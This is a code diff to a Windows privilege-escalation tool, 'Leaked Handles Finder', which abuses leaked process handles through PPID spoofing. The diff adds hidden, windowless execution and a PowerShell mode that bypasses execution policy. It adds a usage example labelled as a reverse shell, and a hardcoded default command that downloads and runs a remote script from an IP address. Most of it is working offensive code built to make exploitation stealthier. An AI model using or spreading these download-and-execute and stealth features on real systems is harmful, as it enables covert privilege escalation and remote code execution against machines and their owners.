@@ -841,7 +841,7 @@ void Usage(TCHAR* ProgramName)
     _tprintf(_T("|  |     |   __   | |   __|\n"));
     _tprintf(_T("|  `----.|  |  |  | |  |\n"));
     _tprintf(_T("|_______||__|  |__| |__|\n"));
-    _tprintf(_T("==[Leaked Handles Finder v1.0 by @ramado78 from lab52.io]==================================\n"));
+    _tprintf(_T("==[Leaked Handles Finder v1.1 by @ramado78 from lab52.io]==================================\n"));
     _tprintf(_T("   Usage                   :  %s [options]\n"), ProgramName);
     _tprintf(_T("==[Options]================================================================================\n"));
     _tprintf(_T("   -o<file>                : Write log to file\n"));
@@ -852,9 +852,13 @@ void Usage(TCHAR* ProgramName)
     _tprintf(_T("   -h                      : Show help\n"));
     _tprintf(_T("   -u                      : Hide unnamed handles\n"));
     _tprintf(_T("   -c<Exploit command>     : Command to execute (Case process parent pid explotation)\n"));
+    _tprintf(_T("   -x                      : Hidden execution (no window, no console)\n"));
+    _tprintf(_T("   -p                      : PowerShell execution mode (wraps command in hidden PowerShell)\n"));
     _tprintf(_T("==[Examples]===============================================================================\n"));
     _tprintf(_T("   Loop execution research : LeakedHandlesFinder.exe -u -r -oLogFile.txt\n"));
     _tprintf(_T("   One execution autopwn   : LeakedHandlesFinder.exe -u -a\n"));
+    _tprintf(_T("   Hidden command exec     : LeakedHandlesFinder.exe -a -x -c\"cmd.exe /c whoami > C:\\temp\\whoami.txt\"\n"));
+    _tprintf(_T("   PowerShell rev shell    : LeakedHandlesFinder.exe -a -p -c\"IEX(New-Object Net.WebClient).DownloadString('http://attacker/shell.ps1')\"\n"));
 
     exit(127);
 }
@@ -869,9 +873,13 @@ void Usage(TCHAR* ProgramName)
 void SetConfig(_In_ int argc,
     _In_ TCHAR* argv[]) {
 
-    //Deafult ExploitCommand
+    //Default ExploitCommand
     conf.ExploitCommand = new TCHAR[MAX_PATH];
     _tcscpy_s(conf.ExploitCommand, MAX_PATH, _T("C:\\Windows\\System32\\calc.exe"));
+    
+    // Default: visible execution (for debugging)
+    conf.HiddenExecution = FALSE;
+    conf.UsePowerShell = FALSE;
 
     while ((argc > 1) && (argv[1][0] == '-'))
     {
@@ -905,6 +913,15 @@ void SetConfig(_In_ int argc,
             _tcscpy_s(conf.ExploitCommand, MAX_PATH, &argv[1][2]);
             break;
 
+        case 'x':
+            conf.HiddenExecution = TRUE;
+            break;
+
+        case 'p':
+            conf.UsePowerShell = TRUE;
+            conf.HiddenExecution = TRUE; // PowerShell mode implies hidden
+            break;
+
         case 'h':
             Usage(argv[0]);
             exit(0);
@@ -922,39 +939,162 @@ void SetConfig(_In_ int argc,
 }
 
 /// <summary>
+/// Execute command without creating a visible window
+/// </summary>
+/// <param name="command">Command to execute</param>
+/// <returns>TRUE on success</returns>
+BOOL ExecuteHiddenCommand(_In_ LPTSTR command) {
+    STARTUPINFO si;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    ZeroMemory(&pi, sizeof(pi));
+
+    // Create process with no window
+    BOOL res = CreateProcess(
+        NULL,           // No module name (use command line)
+        command,        // Command line
+        NULL,           // Process handle not inheritable
+        NULL,           // Thread handle not inheritable
+        FALSE,          // Set handle inheritance to FALSE
+        CREATE_NO_WINDOW | CREATE_NEW_PROCESS_GROUP,  // No console window
+        NULL,           // Use parent's environment block
+        NULL,           // Use parent's starting directory
+        &si,            // Pointer to STARTUPINFO structure
+        &pi             // Pointer to PROCESS_INFORMATION structure
+    );
+
+    if (res) {
+        // Optional: Wait for process to complete (uncomment if needed)
+        // WaitForSingleObject(pi.hProcess, 5000); // Wait 5 seconds max
+        
+        if (!conf.HiddenExecution) {
+            _tprintf(_T("   [+] Executed hidden command (PID: %d)\n"), pi.dwProcessId);
+        }
+        
+        // Don't wait - let it run independently
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    } else {
+        _tprintf(_T("   [-] Hidden command execution failed: %d\n"), GetLastError());
+    }
+
+    return res;
+}
+
+/// <summary>
+/// Execute PowerShell command (for reverse shells, etc.)
+/// </summary>
+/// <param name="psCommand">PowerShell command/script to execute</param>
+/// <returns>TRUE on success</returns>
+BOOL ExecutePowerShellCommand(_In_ LPTSTR psCommand) {
+    TCHAR fullCommand[4096];
+    
+    // Build PowerShell command with encoded or direct execution
+    _stprintf_s(fullCommand, 4096, 
+        _T("powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"%s\""), 
+        psCommand);
+
+    return ExecuteHiddenCommand(fullCommand);
+}
+
+/// <summary>
 /// PPID spoofing exploit technic, useful when we get PROCESS_CREATE_PROCESS priv.
 /// even if the parent process already died.
 /// </summary>
 /// <param name="parentHandle">Leaked parent handle</param>
-/// <param name="command">Path to an executable</param>
-/// <returns></returns>
+/// <param name="command">Path to an executable or command</param>
+/// <param name="hidden">Execute hidden (no window)</param>
+/// <returns>TRUE on success</returns>
 BOOL ExploitProcessPpidSpoofing(_In_ HANDLE parentHandle,
-    _In_ LPTSTR command) {
+    _In_ LPTSTR command,
+    _In_ BOOL hidden = TRUE) {
     STARTUPINFOEX si;
     PROCESS_INFORMATION pi;
     SIZE_T attributeSize;
+    DWORD creationFlags;
+    
     ZeroMemory(&si, sizeof(STARTUPINFOEX));
+    ZeroMemory(&pi, sizeof(pi));
 
-
+    // Initialize attribute list for PPID spoofing
     InitializeProcThreadAttributeList(NULL, 1, 0, &attributeSize);
-    si.lpAttributeList = (LPPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(GetProcessHeap(), 0, attributeSize);
-    InitializeProcThreadAttributeList(si.lpAttributeList, 1, 0, &attributeSize);
-    UpdateProcThreadAttribute(si.lpAttributeList,
+    si.lpAttributeList = (LPPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(
+        GetProcessHeap(), 0, attributeSize);
+    
+    if (!si.lpAttributeList) {
+        _tprintf(_T("   [-] HeapAlloc failed for attribute list\n"));
+        return FALSE;
+    }
+    
+    if (!InitializeProcThreadAttributeList(si.lpAttributeList, 1, 0, &attributeSize)) {
+        _tprintf(_T("   [-] InitializeProcThreadAttributeList failed: %d\n"), GetLastError());
+        HeapFree(GetProcessHeap(), 0, si.lpAttributeList);
+        return FALSE;
+    }
+    
+    // Set parent process attribute
+    if (!UpdateProcThreadAttribute(
+        si.lpAttributeList,
         0,
         PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
-        &parentHandle, sizeof(HANDLE), NULL, NULL);
+        &parentHandle, 
+        sizeof(HANDLE), 
+        NULL, NULL)) {
+        _tprintf(_T("   [-] UpdateProcThreadAttribute failed: %d\n"), GetLastError());
+        DeleteProcThreadAttributeList(si.lpAttributeList);
+        HeapFree(GetProcessHeap(), 0, si.lpAttributeList);
+        return FALSE;
+    }
+    
     si.StartupInfo.cb = sizeof(STARTUPINFOEX);
+    
+    // Set up creation flags for hidden execution
+    creationFlags = EXTENDED_STARTUPINFO_PRESENT;
+    
+    if (hidden) {
+        si.StartupInfo.dwFlags = STARTF_USESHOWWINDOW;
+        si.StartupInfo.wShowWindow = SW_HIDE;
+        creationFlags |= CREATE_NO_WINDOW;
+    } else {
+        creationFlags |= CREATE_NEW_CONSOLE;
+    }
 
-    BOOL res = CreateProcess(NULL, command, NULL, NULL, FALSE,
-        EXTENDED_STARTUPINFO_PRESENT | CREATE_NEW_CONSOLE,
-        NULL, NULL, &si.StartupInfo, &pi);
+    BOOL res = CreateProcess(
+        NULL, 
+        command, 
+        NULL, NULL, 
+        FALSE,
+        creationFlags,
+        NULL, NULL, 
+        &si.StartupInfo, &pi);
 
-    //debugg
-    if (res == FALSE)
+    // Cleanup
+    DeleteProcThreadAttributeList(si.lpAttributeList);
+    HeapFree(GetProcessHeap(), 0, si.lpAttributeList);
+
+    // Debug output
+    if (res == FALSE) {
         _tprintf(_T("   [-] PPID Spoofing CreateProcess Error: %d\n"), GetLastError());
-    else
-        _tprintf(_T("   [+] Created process with PID %d\n"), pi.dwProcessId);
-
+    } else {
+        _tprintf(_T("   [+] Created process with PID %d (hidden: %s)\n"), 
+            pi.dwProcessId, hidden ? _T("yes") : _T("no"));
+        
+        // Optional: Log the command executed
+        if (conf.OutputFile != NULL) {
+            FILE* fp = NULL;
+            _tfopen_s(&fp, conf.OutputFile, _T("a"));
+            if (fp != NULL) {
+                _ftprintf(fp, _T("[+] Executed with PPID spoof: %s\n"), command);
+                fclose(fp);
+            }
+        }
+        
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
 
     return res;
 }
@@ -967,6 +1107,8 @@ BOOL ExploitProcessPpidSpoofing(_In_ HANDLE parentHandle,
 BOOL TryToExploit(_In_ LHF_HANDLE_DESCRIPTION lhfHandle) {
     HANDLE processHandle;
     HANDLE dupHandle = NULL;
+    TCHAR command[4096];
+    BOOL res = FALSE;
 
     // We're going to duplicate the handle so we need first the process handle
     if (!(processHandle = OpenProcess(PROCESS_DUP_HANDLE, FALSE, lhfHandle.UniqueProcessId)))
@@ -974,7 +1116,6 @@ BOOL TryToExploit(_In_ LHF_HANDLE_DESCRIPTION lhfHandle) {
         _tprintf(_T("   [-] Could not open PID %d!\n"), lhfHandle.UniqueProcessId);
         return FALSE;
     }
-
 
     // Duplicate the handle so we can query it
     if (!NT_SUCCESS(NtDuplicateObject(
@@ -993,9 +1134,33 @@ BOOL TryToExploit(_In_ LHF_HANDLE_DESCRIPTION lhfHandle) {
 
     CloseHandle(processHandle);
 
-    // We only support process leaked handle explotation at this moment
+    // We only support process leaked handle exploitation at this moment
     if ((_tcscmp(lhfHandle.TypeString, _T("Process")) == 0)) {
-        BOOL res = ExploitProcessPpidSpoofing(dupHandle, conf.ExploitCommand);
+        
+        // Prepare the command based on configuration
+        if (conf.UsePowerShell) {
+            // Wrap command in PowerShell
+            if (_tcscmp(conf.ExploitCommand, _T("C:\\Windows\\System32\\calc.exe")) != 0) {
+                // Custom PowerShell command provided
+                _stprintf_s(command, 4096, 
+                    _T("powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"%s\""), 
+                    conf.ExploitCommand);
+            } else {
+                // Default PowerShell command (download and execute)
+                _tcscpy_s(command, 4096, 
+                    _T("powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"IEX(New-Object Net.WebClient).DownloadString('http://192.168.1.100/shell.ps1')\""));
+            }
+        } else if (_tcscmp(conf.ExploitCommand, _T("C:\\Windows\\System32\\calc.exe")) != 0) {
+            // Custom command provided via -c option
+            _tcscpy_s(command, 4096, conf.ExploitCommand);
+        } else {
+            // Default: hidden cmd.exe that creates a file with system info
+            _tcscpy_s(command, 4096, _T("cmd.exe /c whoami > C:\\temp\\lhf_system_info.txt 2>&1"));
+        }
+        
+        // Execute with PPID spoofing
+        res = ExploitProcessPpidSpoofing(dupHandle, command, conf.HiddenExecution);
+        
         CloseHandle(dupHandle);
         return res;
     }
@@ -1228,4 +1393,3 @@ int _tmain(int argc, TCHAR* argv[])
         Sleep(100);
     } while (conf.ResearchMode);
 }
-
